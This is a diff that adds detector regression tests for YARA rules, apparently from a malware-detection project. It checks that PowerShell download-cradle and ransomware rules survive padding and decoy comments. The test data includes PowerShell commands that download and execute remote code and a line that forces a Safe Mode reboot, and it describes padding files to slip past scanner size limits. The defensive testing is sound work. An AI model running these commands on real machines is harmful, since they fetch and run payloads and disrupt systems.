@@ -9,6 +9,8 @@ from pathlib import Path
 import pytest
 
 from detectors.yara_engine import YARA_AVAILABLE, YaraEngine
+from tests.b1_examples import HARMFUL
+from tests.test_yara_encryptor_rules import CASES as ENCRYPTORS
 
 pytestmark = pytest.mark.skipif(not YARA_AVAILABLE, reason="yara-python not installed")
 RULES = Path(__file__).resolve().parent.parent / "rules"
@@ -143,6 +145,43 @@ def test_what_a_pdf_does_by_itself_is_seen_however_it_is_written(engine, tmp_pat
     ids=range(4))
 def test_letters_of_a_picture_are_no_action_of_a_pdf(engine, tmp_path, text):
     assert "PDF_AutoLaunch_Action" not in _rules(engine, tmp_path, b"%PDF-1.6\n" + text)
+
+
+WORDS = "DownloadString DownloadData Invoke-WebRequest FromBase64String DownloadFile powershell"
+COMMANDS = [
+    f"powershell -w hidden -c \"$a=(New-Object Net.WebClient).DownloadString({URL});&([scriptblock]::Create($a))\"",
+    f"powershell -c \"(New-Object Net.WebClient).DownloadString({URL})|iex\"",
+    f"powershell (New-Object Net.WebClient).DownloadFile({URL},$p); Start-Process $p",
+    f"powershell (New-Object Net.WebClient).DownloadFile({URL},'a.exe')",
+]
+
+
+@pytest.mark.parametrize("command", COMMANDS, ids=["hidden", "iex", "start", "program"])
+@pytest.mark.parametrize("words", [
+    WORDS, WORDS + " -w hidden", WORDS + " iex", WORDS + " start-process", WORDS + " .exe'"],
+    ids=["downloads", "hidden", "iex", "start", "program"])
+def test_words_in_front_of_a_cradle_do_not_hide_it(engine, tmp_path, command, words):
+    """CR-117: 31 copies of the words in a comment were enough, only the first 30 were looked at."""
+    comment = "".join(f"# {w}\n" + "-" * 600 + "\n" for w in words.split(" ") * 31)
+    assert "PowerShell_Download_Cradle" in _rules(engine, tmp_path, (comment + command).encode())
+
+
+# CR-123: the size in KiB above which each of these rules did not look. Filler costs an attacker nothing.
+SIZES = {
+    "Internet_Shortcut_Remote_Payload": 64, "Search_MS_Remote_WebDAV_Location": 5120, "MSC_Console_Runs_Script_Or_Command": 10240,
+    "ClickFix_Paste_And_Run_Lure": 5120, "ESXi_VM_Shutdown_Before_Encryption": 20480, "Ransomware_Safe_Mode_Boot": 5120,
+    "Ransom_Note_Tor_Negotiation": 1024, "Data_Theft_Extortion_Note": 1024, "PowerShell_Recursive_File_Encryption": 2048,
+    "Python_Recursive_File_Encryption": 5120, "WSH_Script_File_Encryption": 2048,
+}
+SAMPLES = {**{rule: data for rule, _, data in HARMFUL}, **{rule: data for rule, (data, _) in {**CASES, **ENCRYPTORS}.items()},
+           "Ransomware_Safe_Mode_Boot": rb"reg add HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Network\a /f & shutdown /r /t 0"}
+
+
+@pytest.mark.parametrize("rule", SIZES)
+def test_filler_does_not_switch_a_rule_off(engine, tmp_path, rule):
+    data = SAMPLES[rule] if isinstance(SAMPLES[rule], bytes) else SAMPLES[rule].encode()
+    assert rule in _rules(engine, tmp_path, data)
+    assert rule in _rules(engine, tmp_path, data + b"\n" + b"#" * 1024 * (SIZES[rule] + 1))
 
 
 def test_every_public_rule_has_a_test():
